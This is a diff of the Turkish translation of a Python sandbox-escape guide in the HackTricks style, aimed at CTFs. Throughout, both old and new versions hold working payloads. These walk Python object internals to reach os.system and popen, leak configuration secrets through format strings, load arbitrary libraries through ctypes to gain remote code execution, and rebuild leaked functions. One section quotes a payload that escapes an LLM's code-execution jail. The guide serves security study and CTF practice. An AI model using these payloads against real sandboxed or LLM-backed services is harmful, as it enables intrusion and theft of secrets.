+Burada, **yüklenmiş daha tehlikeli işlevlerin nasıl kolayca keşfedilebileceğini** açıklamak ve daha güvenilir istismar yöntemleri önermek istiyorum.
 
-#### Bypass'larla alt sınıflara erişme
+#### <span class="translation-source-anchor" id="accessing-subclasses-with-bypasses"></span>Alt sınıflara atlatma yöntemleriyle erişme
 
-Bu tekniğin en hassas noktalarından biri **temel alt sınıflara erişebilmek**. Önceki örneklerde bu, `''.__class__.__base__.__subclasses__()` kullanılarak yapılıyordu, ancak **başka olası yollar da var**:
+Bu tekniğin en hassas yönlerinden biri, **temel alt sınıflara erişebilmektir**. Önceki örneklerde bu, `''.__class__.__base__.__subclasses__()` kullanılarak yapılıyordu, ancak **başka olası yollar** da vardır:
 
 ```python
 #You can access the base from mostly anywhere (in regular conditions)
@@ -583,22 +583,22 @@ defined_func.__class__.__base__.__subclasses__()
 (''|attr('\x5f\x5fclass\x5f\x5f')|attr('\x5f\x5fmro\x5f\x5f')|attr('\x5f\x5fgetitem\x5f\x5f')(1)|attr('\x5f\x5fsubclasses\x5f\x5f')()|attr('\x5f\x5fgetitem\x5f\x5f')(132)|attr('\x5f\x5finit\x5f\x5f')|attr('\x5f\x5fglobals\x5f\x5f')|attr('\x5f\x5fgetitem\x5f\x5f')('popen'))('cat+flag.txt').read()
 ```
 
-### Yüklenmiş tehlikeli kütüphaneleri bulma
+### <span class="translation-source-anchor" id="finding-dangerous-libraries-loaded"></span>Yüklenmiş tehlikeli kütüphaneleri bulma
 
-Örneğin, **`sys`** kütüphanesiyle **rastgele kütüphaneleri import etmenin** mümkün olduğunu bilerek, **içlerinde sys import etmiş olan yüklenmiş tüm modülleri** arayabilirsiniz:
+Örneğin, **`sys`** kütüphanesiyle **istenen herhangi bir kütüphaneyi içe aktarmanın** mümkün olduğunu biliyorsanız, **içlerinde sys'i içe aktarmış olan yüklü tüm modülleri** arayabilirsiniz:
 
 ```python
 [ x.__name__ for x in ''.__class__.__base__.__subclasses__() if "wrapper" not in str(x.__init__) and "sys" in x.__init__.__globals__ ]
 ['_ModuleLock', '_DummyModuleLock', '_ModuleLockManager', 'ModuleSpec', 'FileLoader', '_NamespacePath', '_NamespaceLoader', 'FileFinder', 'zipimporter', '_ZipImportResourceReader', 'IncrementalEncoder', 'IncrementalDecoder', 'StreamReaderWriter', 'StreamRecoder', '_wrap_close', 'Quitter', '_Printer', 'WarningMessage', 'catch_warnings', '_GeneratorContextManagerBase', '_BaseExitStack', 'Untokenizer', 'FrameSummary', 'TracebackException', 'CompletedProcess', 'Popen', 'finalize', 'NullImporter', '_HackedGetData', '_localized_month', '_localized_day', 'Calendar', 'different_locale', 'SSLObject', 'Request', 'OpenerDirector', 'HTTPPasswordMgr', 'AbstractBasicAuthHandler', 'AbstractDigestAuthHandler', 'URLopener', '_PaddedFile', 'CompressedValue', 'LogRecord', 'PercentStyle', 'Formatter', 'BufferingFormatter', 'Filter', 'Filterer', 'PlaceHolder', 'Manager', 'LoggerAdapter', '_LazyDescr', '_SixMetaPathImporter', 'MimeTypes', 'ConnectionPool', '_LazyDescr', '_SixMetaPathImporter', 'Bytecode', 'BlockFinder', 'Parameter', 'BoundArguments', 'Signature', '_DeprecatedValue', '_ModuleWithDeprecations', 'Scrypt', 'WrappedSocket', 'PyOpenSSLContext', 'ZipInfo', 'LZMACompressor', 'LZMADecompressor', '_SharedFile', '_Tellable', 'ZipFile', 'Path', '_Flavour', '_Selector', 'JSONDecoder', 'Response', 'monkeypatch', 'InstallProgress', 'TextProgress', 'BaseDependency', 'Origin', 'Version', 'Package', '_Framer', '_Unframer', '_Pickler', '_Unpickler', 'NullTranslations']
 ```
 
-Çok sayıda seçenek var ve komutları çalıştırmak için yalnızca birine ihtiyacımız var:
+Bunlardan çok sayıda var ve komutları yürütmek için **yalnızca bir tanesine ihtiyacımız var** :
 
 ```python
 [ x.__init__.__globals__ for x in ''.__class__.__base__.__subclasses__() if "wrapper" not in str(x.__init__) and "sys" in x.__init__.__globals__ ][0]["sys"].modules["os"].system("ls")
 ```
 
-**Komutları çalıştırmak** için kullanılabileceğini bildiğimiz **diğer kütüphanelerle** de aynı şeyi yapabiliriz:
+Aynı şeyi, **komutları yürütmek** için kullanılabileceğini bildiğimiz **diğer kütüphaneler** için de yapabiliriz:
 
 ```python
 #os
@@ -634,7 +634,7 @@ defined_func.__class__.__base__.__subclasses__()
 [ x.__init__.__globals__ for x in ''.__class__.__base__.__subclasses__() if "wrapper" not in str(x.__init__) and "pdb" in x.__init__.__globals__ ][0]["pdb"].os.system("ls")
 ```
 
-Dahası, kötü amaçlı kütüphaneleri yükleyen modülleri bile arayabiliriz:
+Ayrıca, kötü amaçlı kütüphaneleri hangi modüllerin yüklediğini bile arayabiliriz:
 
 ```python
 bad_libraries_names = ["os", "commands", "subprocess", "pty", "importlib", "imp", "sys", "builtins", "pip", "pdb"]
@@ -655,7 +655,7 @@ pdb:
 """
 ```
 
-Ayrıca, **diğer kütüphanelerin** **komut çalıştırmak için fonksiyonları çağırabileceğini** düşünüyorsanız, olası kütüphanelerdeki **fonksiyon adlarına göre** de filtreleme yapabiliriz:
+Dahası, **başka kütüphanelerin** **komutları yürütmek için işlevleri çağırabileceğini** düşünüyorsanız, olası kütüphanelerdeki **işlev adlarına göre** de filtreleme yapabiliriz:
 
 ```python
 bad_libraries_names = ["os", "commands", "subprocess", "pty", "importlib", "imp", "sys", "builtins", "pip", "pdb"]
@@ -690,10 +690,10 @@ __builtins__: _ModuleLock, _DummyModuleLock, _ModuleLockManager, ModuleSpec, Fil
 """
 ```
 
-## Builtins, Globals... için Özyinelemeli Arama
+## <span class="translation-source-anchor" id="recursive-search-of-builtins-globals"></span>Yerleşik Öğeler ve Global Değişkenlerde Özyinelemeli Arama...
 
 > [!WARNING]
-> Bu gerçekten **harika**. **globals, builtins, open gibi bir nesne veya başka herhangi bir şey arıyorsanız**, bu betiği kullanarak **bu nesneyi bulabileceğiniz yerleri özyinelemeli olarak arayın.**
+> Bu gerçekten **harika**. globals, builtins, open gibi **bir nesne arıyorsanız** veya başka herhangi bir şey, bu betiği kullanarak **bu nesneyi bulabileceğiniz yerleri özyinelemeli olarak arayın.**
 
 ```python
 import os, sys # Import these to find more gadgets
@@ -811,16 +811,16 @@ if __name__ == "__main__":
     main()
 ```
 
-You can check the output of this script on this page:
+Bu betiğin çıktısını şu sayfada inceleyebilirsiniz:
 
 
 {{#ref}}
 https://github.com/carlospolop/hacktricks/blob/master/generic-methodologies-and-resources/python/bypass-python-sandboxes/broken-reference/README.md
 {{#endref}}
 
-## Python Format String
+## <span class="translation-source-anchor" id="python-format-string"></span>Python Biçim Dizeleri
 
-Python'da **formatlanacak** bir **string** gönderirseniz, **Python'ın dahili bilgilerine** erişmek için `{}` kullanabilirsiniz. Örneğin, globals veya builtins'a erişmek için önceki örnekleri kullanabilirsiniz.<sup>[[14]](#references)</sup>
+Python'a **biçimlendirilecek** bir **dize** **gönderirseniz**, `{}` kullanarak **Python'ın dahili bilgilerine** erişebilirsiniz. Örneğin, global değişkenlere veya yerleşik öğelere erişmek için önceki örnekleri kullanabilirsiniz.<sup>[[14]](#references)</sup>
 
 ```python
 # Example from https://www.geeksforgeeks.org/vulnerability-in-str-format-in-python/
@@ -842,18 +842,18 @@ st = "{people_obj.__init__.__globals__[CONFIG][KEY]}"
 get_name_for_avatar(st, people_obj = people)
 ```
 
-Normal şekilde **nokta** kullanarak **özniteliklere** `people_obj.__init__` gibi erişebileceğinizi ve **tırnak işareti kullanmadan parantezlerle** `__globals__[CONFIG]` gibi **dict öğelerine** erişebileceğinizi unutmayın.
+**Niteliklere** `people_obj.__init__` gibi **nokta** kullanarak normal şekilde, **sözlük öğelerine** ise tırnak işareti olmadan **köşeli parantezlerle** `__globals__[CONFIG]` erişebileceğinize dikkat edin.
 
-Ayrıca `get_name_for_avatar("{people_obj.__init__.__globals__[os].__dict__}", people_obj = people)` örneğinde olduğu gibi, bir nesnenin öğelerini listelemek için `.__dict__` kullanabileceğinizi de unutmayın.
+Ayrıca, bir nesnenin öğelerini listelemek için `.__dict__` kullanabileceğinizi unutmayın `get_name_for_avatar("{people_obj.__init__.__globals__[os].__dict__}", people_obj = people)`
 
-Format strings ile ilgili diğer ilginç özelliklerden biri de sırasıyla **`!s`**, **`!r`**, **`!a`** ekleyerek belirtilen nesne üzerinde **`str`**, **`repr`** ve **`ascii`** **fonksiyonlarını** **çalıştırabilmenizdir**:
+Biçim dizelerinin bir diğer ilginç özelliği, belirtilen nesnede **işlevleri** **çalıştırabilme** olanağıdır: **`str`**, **`repr`** ve **`ascii`** . Bunun için sırasıyla **`!s`**, **`!r`**, **`!a`** ekleyebilirsiniz:
 
 ```python
 st = "{people_obj.__init__.__globals__[CONFIG][KEY]!a}"
 get_name_for_avatar(st, people_obj = people)
 ```
 
-Ayrıca, sınıflarda **yeni formatter'lar kodlamak** mümkündür:
+Ayrıca, sınıflarda **yeni biçimlendiriciler kodlamak** mümkündür:
 
 ```python
 class HAL9000(object):
@@ -866,17 +866,17 @@ class HAL9000(object):
 #I'm afraid I can't do that.
 ```
 
-**format** **string** örnekleri hakkında daha fazla örneği [**https://pyformat.info/**](https://pyformat.info) adresinde bulabilirsiniz.
+**Daha fazla örnek** için **biçim** **dizesi** örneklerini [**https://pyformat.info/**](https://pyformat.info) adresinde bulabilirsiniz.
 
 > [!CAUTION]
-> Python dahili nesnelerinden hassas bilgileri **okuyacak** gadget'lar için aşağıdaki sayfayı da kontrol edin:
+> Python'ın dahili nesnelerinden **hassas bilgileri okuyabilen** araçlar için şu sayfaya da göz atın:
 
 
 {{#ref}}
 ../python-internal-read-gadgets.md
 {{#endref}}
 
-### Hassas Bilgi İfşası Payload'ları
+### <span class="translation-source-anchor" id="sensitive-information-disclosure-payloads"></span>Hassas Bilgi İfşası Yükleri
 
 ```python
 {whoami.__class__.__dict__}
@@ -894,22 +894,22 @@ x = new_user.User(username='{i.find.__globals__[so].mapperlib.sys.modules[__main
 str(x) # Out: clueless
 ```
 
-### LLM Jails bypass
+### <span class="translation-source-anchor" id="llm-jails-bypass"></span>LLM Jail'lerini Aşma
 
-[Buradan](https://www.cyberark.com/resources/threat-research-blog/anatomy-of-an-llm-rce): `().class.base.subclasses()[108].load_module('os').system('dir')`.<sup>[[12]](#references)</sup>
+Şuradan [buraya](https://www.cyberark.com/resources/threat-research-blog/anatomy-of-an-llm-rce): `().class.base.subclasses()[108].load_module('os').system('dir')`.<sup>[[12]](#references)</sup>
 
-### Format string'den RCE'ye: kütüphaneleri yükleme
+### <span class="translation-source-anchor" id="from-format-to-rce-loading-libraries"></span>Biçim Dizelerinden Kitaplıkları Yükleyerek RCE'ye
 
-[Bu writeup'taki **TypeMonkey chall**'e](https://corgi.rip/posts/buckeye-writeups/) göre, Python'daki format string zafiyetinden yararlanarak diskten rastgele kütüphaneler yüklemek mümkün.<sup>[[13]](#references)</sup>
+[**Bu yazıdaki TypeMonkey görevi**](https://corgi.rip/posts/buckeye-writeups/)'ne göre, Python'daki biçim dizesi güvenlik açığından yararlanarak diskten rastgele kitaplıklar yüklemek mümkündür.<sup>[[13]](#references)</sup>
 
-Hatırlatma olarak, Python'da her işlem gerçekleştirildiğinde bir fonksiyon yürütülür. Örneğin `2*3`, **`(2).mul(3)`** işlevini; **`{'a':'b'}['a']`** ise **`{'a':'b'}.__getitem__('a')`** işlevini yürütür.
+Hatırlatma olarak, Python'da bir işlem gerçekleştirildiğinde her seferinde bir işlev çalıştırılır. Örneğin, `2*3` ifadesi **`(2).mul(3)`** çalıştırır; **`{'a':'b'}['a']`** ifadesi ise **`{'a':'b'}.__getitem__('a')`** olur.
 
-Bunun gibi daha fazla örneği [**Python calls olmadan yürütme**](#python-execution-without-calls) bölümünde bulabilirsiniz.
+Buna benzer daha fazla örneği [**Çağrı yapmadan Python kodu çalıştırma**](#python-execution-without-calls) bölümünde bulabilirsiniz.
 
-Python format string zafiyeti fonksiyon yürütmeye izin vermez (parantez kullanmaya izin vermez), bu nedenle `'{0.system("/bin/sh")}'.format(os)` gibi bir yöntemle RCE elde etmek mümkün değildir.\
-Ancak `[]` kullanmak mümkündür. Bu nedenle, yaygın bir Python kütüphanesindeki **`__getitem__`** veya **`__getattr__`** metodu rastgele kod yürütüyorsa, RCE elde etmek için bu metotlardan yararlanmak mümkündür.
+Python biçim dizesi güvenlik açığı işlev çalıştırmaya izin vermez (köşeli parantez kullanılamaz), bu nedenle `'{0.system("/bin/sh")}'.format(os)` gibi bir yöntemle RCE elde etmek mümkün değildir.\
+Ancak `[]` kullanmak mümkündür. Bu nedenle, yaygın bir Python kitaplığında rastgele kod çalıştıran bir **`__getitem__`** veya **`__getattr__`** yöntemi varsa, bu yöntemlerden yararlanarak RCE elde etmek mümkündür.
 
-Python'da böyle bir gadget arayan writeup, bu [**Github arama sorgusunu**](https://github.com/search?q=repo%3Apython%2Fcpython+%2Fdef+%28__getitem__%7C__getattr__%29%2F+path%3ALib%2F+-path%3ALib%2Ftest%2F&type=code) öneriyor. Burada şu [örneği](https://github.com/python/cpython/blob/43303e362e3a7e2d96747d881021a14c7f7e3d0b/Lib/ctypes/__init__.py#L463) bulmuş:
+Python'da bu tür bir araç arayan yazı, şu [**GitHub arama sorgusunu**](https://github.com/search?q=repo%3Apython%2Fcpython+%2Fdef+%28__getitem__%7C__getattr__%29%2F+path%3ALib%2F+-path%3ALib%2Ftest%2F&type=code) öneriyor. Bulduğu [şu](https://github.com/python/cpython/blob/43303e362e3a7e2d96747d881021a14c7f7e3d0b/Lib/ctypes/__init__.py#L463):
 
 ```python
 class LibraryLoader(object):
@@ -933,22 +933,22 @@ cdll = LibraryLoader(CDLL)
 pydll = LibraryLoader(PyDLL)
 ```
 
-Bu gadget, **diskten bir kütüphane yüklemeye** olanak tanır. Bu nedenle, saldırıya uğrayan sunucuya yüklenecek kütüphaneyi doğru şekilde derleyip bir şekilde **yazmak veya yüklemek** gerekir.
+Bu araç, **diskten bir kitaplık yüklemeyi** sağlar. Bu nedenle, doğru şekilde derlenmiş kitaplığı saldırıya uğrayan sunucuya yüklemek için bir şekilde **yazmak veya yüklemek** gerekir.
 
 ```python
 '{i.find.__globals__[so].mapperlib.sys.modules[ctypes].cdll[/path/to/file]}'
 ```
 
-Challenge aslında, sunucunun diskinde rastgele dosyalar oluşturulmasına olanak tanıyan başka bir sunucu güvenlik açığından yararlanıyor.
+Bu meydan okuma, aslında sunucuda rastgele dosyalar oluşturmaya imkân veren başka bir güvenlik açığından yararlanıyor.
 
-## Python Nesnelerini İnceleme
+## <span class="translation-source-anchor" id="dissecting-python-objects"></span>Python Nesnelerinin İncelenmesi
 
 > [!TIP]
-> **Python bytecode** hakkında derinlemesine **öğrenmek** istiyorsanız, konuyla ilgili şu **harika** yazıyı okuyun: [**https://towardsdatascience.com/understanding-python-bytecode-e7edaae8734d**](https://towardsdatascience.com/understanding-python-bytecode-e7edaae8734d)
+> Bu konuda **derinlemesine bilgi edinmek** için **Python bayt kodu** hakkındaki şu **harika** yazıyı okuyun: [**https://towardsdatascience.com/understanding-python-bytecode-e7edaae8734d**](https://towardsdatascience.com/understanding-python-bytecode-e7edaae8734d)
 
-Bazı CTF'lerde, **flag'in bulunduğu özel bir fonksiyonun** adı verilebilir ve onu çıkarmak için **fonksiyonun** **iç işleyişini** görmeniz gerekebilir.
+Bazı CTF'lerde, bayrağın bulunduğu **özel bir işlevin adı** verilebilir ve onu çıkarmak için **işlevin** **iç işleyişini** incelemeniz gerekebilir.
 
-İncelenecek fonksiyon:
+İncelenecek işlev şu:
 
 ```python
 def get_flag(some_input):
@@ -961,7 +961,7 @@ def get_flag(some_input):
         return "Nope"
 ```
 
-#### dir
+#### <span class="translation-source-anchor" id="dir"></span>dizin
 
 ```python
 dir() #General dir() to find what we have loaded
@@ -970,9 +970,9 @@ dir(get_flag) #Get info tof the function
 ['__call__', '__class__', '__closure__', '__code__', '__defaults__', '__delattr__', '__dict__', '__doc__', '__format__', '__get__', '__getattribute__', '__globals__', '__hash__', '__init__', '__module__', '__name__', '__new__', '__reduce__', '__reduce_ex__', '__repr__', '__setattr__', '__sizeof__', '__str__', '__subclasshook__', 'func_closure', 'func_code', 'func_defaults', 'func_dict', 'func_doc', 'func_globals', 'func_name']
 ```
 
-#### globals
+#### <span class="translation-source-anchor" id="globals"></span>genel değişkenler
 
-`__globals__` and `func_globals`(Same) Global ortamı elde eder. Örnekte bazı içe aktarılmış modülleri, bazı global değişkenleri ve değerlerini görebilirsiniz:
+`__globals__` ve `func_globals` (aynı) genel ortamı elde eder. Örnekte, içe aktarılmış bazı modülleri, bazı genel değişkenleri ve tanımlanmış içeriklerini görebilirsiniz:
 
 ```python
 get_flag.func_globals
@@ -983,11 +983,11 @@ get_flag.__globals__
 CustomClassObject.__class__.__init__.__globals__
 ```
 
-[**Global'ları edinmek için daha fazla yere buradan bakın**](#globals-and-locals)
+[**Genel değişkenleri elde edebileceğiniz başka yerleri burada görün**](#globals-and-locals)
 
-### **Fonksiyon koduna erişme**
+### <span class="translation-source-anchor" id="accessing-the-function-code"></span>**İşlevin koduna erişme**
 
-**`__code__`** ve `func_code`: Fonksiyonun **kod nesnesini edinmek** için bu fonksiyon **özniteliğine erişebilirsiniz**.
+**`__code__`** ve `func_code`: İşlevin **özniteliğine** **erişerek** işlevin **kod nesnesini elde edebilirsiniz** .
 
 ```python
 # In our current example
@@ -1003,7 +1003,7 @@ dir(get_flag.__code__)
 ['__class__', '__cmp__', '__delattr__', '__doc__', '__eq__', '__format__', '__ge__', '__getattribute__', '__gt__', '__hash__', '__init__', '__le__', '__lt__', '__ne__', '__new__', '__reduce__', '__reduce_ex__', '__repr__', '__setattr__', '__sizeof__', '__str__', '__subclasshook__', 'co_argcount', 'co_cellvars', 'co_code', 'co_consts', 'co_filename', 'co_firstlineno', 'co_flags', 'co_freevars', 'co_lnotab', 'co_name', 'co_names', 'co_nlocals', 'co_stacksize', 'co_varnames']
 ```
 
-### Kod Bilgilerini Edinme
+### <span class="translation-source-anchor" id="getting-code-information"></span>Kod Bilgilerini Alma
 
 ```python
 # Another example
@@ -1051,7 +1051,7 @@ get_flag.__code__.co_code
 'd\x01\x00}\x01\x00d\x02\x00}\x02\x00d\x03\x00d\x04\x00g\x02\x00}\x03\x00|\x00\x00|\x02\x00k\x02\x00r(\x00d\x05\x00Sd\x06\x00Sd\x00\x00S'
 ```
 
-### **Bir fonksiyonun disassembly işlemi**
+### <span class="translation-source-anchor" id="disassembly-a-function"></span>**Bir işlevin makine koduna ayrıştırılması**
 
 ```python
 import dis
@@ -1081,7 +1081,7 @@ dis.dis(get_flag)
              47 RETURN_VALUE
 ```
 
-Python sandbox'ta `dis` modülünü import edemiyorsanız, fonksiyonun **bytecode**'unu (`get_flag.func_code.co_code`) alıp yerel olarak **disassemble** edebileceğinizi unutmayın. Yüklenen değişkenlerin (`LOAD_CONST`) içeriğini göremezsiniz; ancak `LOAD_CONST`, yüklenen değişkenin offset'ini de belirttiğinden, bu değişkenleri (`get_flag.func_code.co_consts`) içinden tahmin edebilirsiniz.
+Python korumalı alanında `dis` modülünü **içe aktaramıyorsanız** , işlevin **bayt kodunu** (`get_flag.func_code.co_code`) elde edip yerel ortamda **çözümleyebilirsiniz** . Yüklenen değişkenlerin içeriğini (`LOAD_CONST`) göremezsiniz; ancak `LOAD_CONST`, yüklenen değişkenin ofsetini de bildirdiğinden, bunları (`get_flag.func_code.co_consts`) üzerinden tahmin edebilirsiniz.
 
 ```python
 dis.dis('d\x01\x00}\x01\x00d\x02\x00}\x02\x00d\x03\x00d\x04\x00g\x02\x00}\x03\x00|\x00\x00|\x02\x00k\x02\x00r(\x00d\x05\x00Sd\x06\x00Sd\x00\x00S')
@@ -1105,10 +1105,10 @@ dis.dis('d\x01\x00}\x01\x00d\x02\x00}\x02\x00d\x03\x00d\x04\x00g\x02\x00}\x03\x0
          47 RETURN_VALUE
 ```
 
-## Python Derleme
+## <span class="translation-source-anchor" id="compiling-python"></span>Python Derleme
 
-Şimdi, bir şekilde **çalıştıramadığınız bir fonksiyonun bilgilerini dump edebildiğinizi**, ancak onu **çalıştırmanız** **gerektiğini** varsayalım.\
-Aşağıdaki örnekte olduğu gibi, o fonksiyonun **code object'ine erişebilirsiniz**, ancak sadece disassemble çıktısını okuyarak flag'in nasıl hesaplanacağını **bilemezsiniz** (_daha karmaşık bir `calc_flag` fonksiyonu hayal edin_).<sup>[[3]](#references)</sup>
+Şimdi, çalıştıramadığınız bir işlev hakkındaki bilgileri bir şekilde **dökümleyebildiğinizi** , ancak sızdırılan işlevi **çalıştırmanız** **gerektiğini** varsayalım.\
+Aşağıdaki örnekte olduğu gibi, söz konusu işlevin **kod nesnesine erişebilirsiniz** ; ancak yalnızca ayrıştırma çıktısını okuyarak bayrağın nasıl hesaplanacağını **bilemezsiniz** (_daha karmaşık bir `calc_flag` işlevi olduğunu düşünün_).<sup>[[3]](#references)</sup>
 
 ```python
 def get_flag(some_input):
@@ -1123,9 +1123,9 @@ def get_flag(some_input):
         return "Nope"
 ```
 
-### Code object oluşturma
+### <span class="translation-source-anchor" id="creating-the-code-object"></span>Kod nesnesini oluşturma
 
-Öncelikle, leak edilen fonksiyonumuzu çalıştırmak için bir code object'i **nasıl oluşturup çalıştıracağımızı** bilmemiz gerekiyor:
+Öncelikle, sızdırılan işlevimizi çalıştırmak üzere bir kod nesnesi oluşturabilmek için **kod nesnesinin nasıl oluşturulup çalıştırılacağını** bilmemiz gerekir:
 
 ```python
 code_type = type((lambda: None).__code__)
@@ -1147,7 +1147,7 @@ function_type(code_obj, mydict, None, None, None)("secretcode")
 ```
 
 > [!TIP]
-> Python sürümüne bağlı olarak `code_type` parametrelerinin sırası farklı olabilir. Kullandığınız Python sürümündeki parametre sırasını öğrenmenin en iyi yolu şunu çalıştırmaktır:
+> Python sürümüne bağlı olarak `code_type` **parametrelerinin** **sırası değişebilir**. Kullandığınız Python sürümündeki parametre sırasını öğrenmenin en iyi yolu şunu çalıştırmaktır:
 >
 > ```
 > import types
@@ -1155,10 +1155,10 @@ function_type(code_obj, mydict, None, None, None)("secretcode")
 > 'code(argcount, posonlyargcount, kwonlyargcount, nlocals, stacksize,\n      flags, codestring, constants, names, varnames, filename, name,\n      firstlineno, lnotab[, freevars[, cellvars]])\n\nCreate a code object.  Not for the faint of heart.'
 > ```
 
-### Leak edilmiş bir fonksiyonun yeniden oluşturulması
+### <span class="translation-source-anchor" id="recreating-a-leaked-function"></span>Sızdırılmış bir işlevi yeniden oluşturma
 
 > [!WARNING]
-> Aşağıdaki örnekte, fonksiyonu yeniden oluşturmak için gereken tüm verileri doğrudan fonksiyonun code object'inden alacağız. **Gerçek bir örnekte**, fonksiyonu çalıştırmak için gereken tüm **değerleri** leak etmeniz gerekecek.
+> Aşağıdaki örnekte, işlevi yeniden oluşturmak için gereken tüm verileri doğrudan işlevin kod nesnesinden alacağız. Gerçek bir **örnekte**, işlevi çalıştırmak için gereken tüm **değerler** **`code_type`** , **sızdırmanız gereken şeydir**.
 
 ```python
 fc = get_flag.__code__
@@ -1171,10 +1171,10 @@ function_type(code_obj, mydict, None, None, None)("secretcode")
 #ThisIsTheFlag
 ```
 
-### Savunmaları Atlatma
+### <span class="translation-source-anchor" id="bypass-defenses"></span>Savunmaları Aşma
 
-Bu yazının başındaki önceki örneklerde, **`compile` işlevini kullanarak herhangi bir python kodunun nasıl çalıştırılacağını** görebilirsiniz. Bu ilginçtir çünkü döngüler ve diğer her şey dahil **tüm scriptleri tek satırda** çalıştırabilirsiniz (aynısını **`exec`** kullanarak da yapabiliriz).\
-Her neyse, bazen yerel bir makinede **derlenmiş bir nesne oluşturup** bunu **CTF makinesinde** çalıştırmak faydalı olabilir (örneğin, CTF'de `compiled` işlevi olmadığı için).
+Bu yazının başındaki önceki örneklerde, **`compile` işlevini kullanarak herhangi bir Python kodunun nasıl çalıştırılacağını görebilirsiniz**. Bu ilginç çünkü döngüler ve diğer her şeyle birlikte tüm **betikleri** tek bir **satırda** çalıştırabilirsiniz (aynısını **`exec`** kullanarak da yapabiliriz).\
+Her neyse, bazen yerel bir makinede **derlenmiş bir nesne** **oluşturup** bunu **CTF makinesinde** çalıştırmak kullanışlı olabilir (örneğin CTF'de `compiled` işlevi olmadığı için).
 
 Örneğin, _./poc.py_ dosyasını okuyan bir işlevi elle derleyip çalıştıralım:
 
@@ -1205,7 +1205,7 @@ codeobj = code_type(0, 0, 3, 64, bytecode, consts, names, (), 'noname', '<module
 function_type(codeobj, mydict, None, None, None)()
 ```
 
-`eval` veya `exec`'e erişemiyorsanız **uygun bir fonksiyon** oluşturabilirsiniz, ancak bu fonksiyonu doğrudan çağırmak genellikle şu hatayla sonuçlanır: _constructor kısıtlı modda erişilebilir değil_. Bu nedenle, bu fonksiyonu çağırmak için **kısıtlı ortamda olmayan bir fonksiyona** ihtiyacınız var.
+`eval` veya `exec` erişiminiz yoksa **uygun bir işlev** oluşturabilirsiniz; ancak bu işlevi doğrudan çağırmak genellikle şu hatayla sonuçlanır: _kısıtlı modda oluşturucuya erişilemiyor_. Bu nedenle, **bu işlevi çağırmak için kısıtlı ortamda olmayan bir işleve ihtiyacınız var.**
 
 ```python
 #Compile a regular print
@@ -1215,22 +1215,22 @@ f = ftype(ctype(1, 1, 1, 67, '|\x00\x00GHd\x00\x00S', (None,), (), ('s',), 'stdi
 f(42)
 ```
 
-## Derlenmiş Python Kodunu Decompile Etme
+## <span class="translation-source-anchor" id="decompiling-compiled-python"></span>Derlenmiş Python Kodunun Tersine Derlenmesi
 
-[**https://www.decompiler.com/**](https://www.decompiler.com) gibi araçlar kullanarak verilen derlenmiş Python kodu **decompile** edilebilir.
+[**https://www.decompiler.com/**](https://www.decompiler.com) gibi araçlarla, verilen derlenmiş Python kodu **tersine derlenebilir**.
 
-**Bu eğitime göz atın**:
+**Şu eğitime göz atın**:
 
 
 {{#ref}}
 ../../basic-forensic-methodology/specific-software-file-type-tricks/.pyc.md
 {{#endref}}
 
-## Çeşitli Python Konuları
+## <span class="translation-source-anchor" id="misc-python"></span>Çeşitli Python Konuları
 
-### Assert
+### <span class="translation-source-anchor" id="assert"></span>Doğrula
 
-Optimizasyonlarla ve `-O` parametresiyle çalıştırılan Python, assert ifadelerini ve **debug** değerine bağlı tüm kodları kaldırır.\
+`-O` parametresiyle optimizasyonlar etkinleştirilerek çalıştırılan Python, assert ifadelerini ve **debug** değerine bağlı tüm kodları kaldırır.\
 Bu nedenle, aşağıdaki gibi kontroller:<sup>[[6]](#references)</sup>
 
 ```python
@@ -1242,28 +1242,28 @@ def check_permission(super_user):
         print(f"\nNot a Super User!!!\n")
 ```
 
-atlatılacaktır
+atlanır
 
 ## <span class="translation-source-anchor" id="references"></span>Kaynaklar
 
 - [1] [Pyjail](https://lbarman.ch/blog/pyjail/)
-- [2] [Python Sandbox'tan Kaçış - CTF Wiki](https://ctf-wiki.github.io/ctf-wiki/pwn/linux/sandbox/python-sandbox-escape/)
-- [3] [Python sandbox'ından kaçış (NdH 2013 quals writeup)](https://blog.delroth.net/2013/03/escaping-a-python-sandbox-ndh-2013-quals-writeup/)
-- [4] [Python 'sandbox'ından kaçış](https://gynvael.coldwind.pl/n/python_sandbox_escape)
+- [2] [Python Korumalı Alanından Kaçış - CTF Wiki](https://ctf-wiki.github.io/ctf-wiki/pwn/linux/sandbox/python-sandbox-escape/)
+- [3] [Python korumalı alanından kaçış (NdH 2013 yeterlilik sınavı çözüm yazısı)](https://blog.delroth.net/2013/03/escaping-a-python-sandbox-ndh-2013-quals-writeup/)
+- [4] [Python 'sandbox' kaçışı](https://gynvael.coldwind.pl/n/python_sandbox_escape)
 - [5] [Eval gerçekten tehlikelidir](https://nedbatchelder.com/blog/201206/eval_really_is_dangerous.html)
-- [6] [Assertion'lar Sizi Nasıl Hack'letebilir](https://infosecwriteups.com/how-assertions-can-get-you-hacked-da22c84fb8f6)
-- [7] [CVE-2023-33733 (ReportLab rl_safe_eval ifade değerlendirme RCE) – NVD](https://nvd.nist.gov/vuln/detail/cve-2023-33733)
-- [8] [c53elyas/CVE-2023-33733 PoC ve write-up](https://github.com/c53elyas/CVE-2023-33733)
-- [9] [0xdf: University (HTB) – RCE elde etmek için xhtml2pdf/ReportLab CVE-2023-33733'ü istismar etme](https://0xdf.gitlab.io/2025/08/09/htb-university.html)
-- [10] [0xdf: HTB Interpreter – Mirth Connect XStream RCE, Mirth hash cracking ve Flask f-string eval yetki yükseltmesi](https://0xdf.gitlab.io/2026/05/30/htb-interpreter.html)
-- [11] [SECCON CTF 2022 Quals: Yazar writeup'ları (İngilizce)](https://blog.arkark.dev/2022/11/18/seccon-en/#misc-latexipy)
-- [12] [Bir LLM RCE'sinin Anatomisi - CyberArk Threat Research Blog](https://www.cyberark.com/resources/threat-research-blog/anatomy-of-an-llm-rce)
-- [13] [BuckeyeCTF 2024 Yazar Writeup'ları](https://corgi.rip/posts/buckeye-writeups/)
-- [14] [GeeksforGeeks – Python'da str.format() güvenlik açığı](https://www.geeksforgeeks.org/vulnerability-in-str-format-in-python/)
-- [15] [ur4ndom – GCTF 2022 Treebox](https://ur4ndom.dev/posts/2022-07-04-gctf-treebox/)
+- [6] [Assert İfadeleri Nasıl Hack'lenmenize Yol Açabilir](https://infosecwriteups.com/how-assertions-can-get-you-hacked-da22c84fb8f6)
+- [7] [CVE-2023-33733 (ReportLab rl_safe_eval ifade değerlendirme RCE'si) – NVD](https://nvd.nist.gov/vuln/detail/cve-2023-33733)
+- [8] [c53elyas/CVE-2023-33733 PoC ve inceleme yazısı](https://github.com/c53elyas/CVE-2023-33733)
